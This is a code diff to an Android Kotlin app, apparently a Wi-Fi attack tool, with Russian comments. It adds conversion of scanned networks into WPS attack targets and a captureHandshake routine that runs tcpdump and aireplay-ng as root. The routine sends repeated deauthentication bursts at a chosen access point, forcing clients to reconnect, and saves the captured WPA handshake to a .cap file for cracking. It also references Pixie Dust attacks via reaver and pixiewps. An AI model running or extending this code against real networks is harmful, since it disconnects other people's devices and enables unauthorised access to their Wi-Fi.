@@ -2,9 +2,12 @@ package com.example.wps
 
 import com.example.BinaryExtractor
 import com.example.DiagnosticLogger
+import com.example.ScannedWifiNetwork
 import com.example.ShellExecutor
 import com.example.ToolLocation
+import kotlinx.coroutines.CoroutineScope
 import kotlinx.coroutines.Dispatchers
+import kotlinx.coroutines.delay
 import kotlinx.coroutines.withContext
 
 /** Вариант атаки Pixie Dust: обычный (`reaver -K 1`) или force (`pixiewps --force`). */
@@ -29,6 +32,19 @@ data class WpsAccessPoint(
 ) {
   val displayName: String get() = ssid.ifBlank { "(скрытая)" }
 }
+
+/** Сеть из системного скана Android как кандидат для WPS-атаки. */
+fun ScannedWifiNetwork.toWpsAccessPoint(): WpsAccessPoint = WpsAccessPoint(
+  bssid = bssid,
+  ssid = if (isHiddenSsid) "" else ssid,
+  channel = channel,
+  rssiDbm = rssiDbm,
+  wpsVersion = if (hasWps) "WPS" else "?",
+  locked = false,
+  vendor = "",
+  securityLabel = encryption.label,
+  fromSystemScan = true,
+)
 
 /** Набор WPS-утилит и подробности их поиска. */
 data class WpsToolSet(
@@ -346,6 +362,83 @@ class WpsAttackManager(
       engine = "reaver",
       elapsedMs = System.currentTimeMillis() - started,
     )
+  }
+
+  /**
+   * Захват WPA-рукопожатия выбранной сети в .cap: tcpdump пишет кадры,
+   * aireplay-ng отправляет деаутентификацию, чтобы клиент заново начал 4-way handshake.
+   * Возвращает путь к файлу или null, если кадров нет.
+   */
+  suspend fun captureHandshake(
+    scope: CoroutineScope,
+    iface: String,
+    bssid: String,
+    channel: Int?,
+    durationSeconds: Int = 25,
+    logger: DiagnosticLogger? = null,
+    onLine: (String) -> Unit = {},
+  ): String? = withContext(Dispatchers.IO) {
+    if (!BSSID_REGEX.matches(bssid)) {
+      onLine("[aircrack] Некорректный BSSID: $bssid")
+      return@withContext null
+    }
+    val tcpdump = shellExecutor.findTool("tcpdump")
+    if (!tcpdump.isAvailable) {
+      onLine("[aircrack] tcpdump не найден — захват рукопожатия невозможен.")
+      return@withContext null
+    }
+    val iw = shellExecutor.findTool("iw")
+    if (channel != null && channel > 0 && iw.isAvailable) {
+      shellExecutor.executeRoot(
+        iw.formatInvocation("dev $iface set channel $channel"),
+        timeoutMs = 2_000L,
+      )
+    }
+    val aireplay = binaryExtractor.resolveAireplay(shellExecutor).toolLocation
+    val capPath = "/data/local/tmp/wm_cap_${bssid.replace(":", "")}_${System.currentTimeMillis()}.cap"
+    shellExecutor.executeRoot("rm -f \"$capPath\"", timeoutMs = 2_000L)
+
+    val captureCmd = tcpdump.formatInvocation("-i \"$iface\" -n -e -s 0 -U -w \"$capPath\"")
+    logger?.logBefore("Захват рукопожатия: $captureCmd")
+    onLine("[aircrack] Захват рукопожатия: $captureCmd")
+    val handle = shellExecutor.startStreamingRoot(
+      scope = scope,
+      command = captureCmd,
+      onStdoutLine = {},
+      onStderrLine = { err -> if (err.isNotBlank()) onLine("[aircrack] $err") },
+    )
+    try {
+      delay(1_500L)
+      var elapsedMs = 1_500L
+      var bursts = 0
+      while (elapsedMs < durationSeconds * 1000L) {
+        if (aireplay != null && bursts < 4) {
+          onLine("[aircrack] Деаутентификация $bssid (попытка ${bursts + 1})")
+          val res = shellExecutor.executeRoot(
+            aireplay.formatInvocation(
+              "-0 4 -a \"$bssid\" --ignore-negative-one \"$iface\"",
+              timeoutSeconds = 12,
+            ),
+            timeoutMs = 15_000L,
+          )
+          logger?.logAfter(res, stepLabel = "aircrack: деаут")
+        }
+        bursts++
+        delay(5_000L)
+        elapsedMs += 5_000L
+      }
+    } finally {
+      handle.stop()
+    }
+
+    val size = shellExecutor.executeRoot("stat -c %s \"$capPath\" 2>/dev/null", timeoutMs = 2_000L)
+      .stdout.trim().toLongOrNull() ?: 0L
+    onLine("[aircrack] Файл: $capPath ($size байт)")
+    if (size <= 24L) {
+      onLine("[aircrack] В файле нет кадров: проверьте канал и monitor mode.")
+      return@withContext null
+    }
+    capPath
   }
 
   // ------------------------------------------------------------------ парсеры
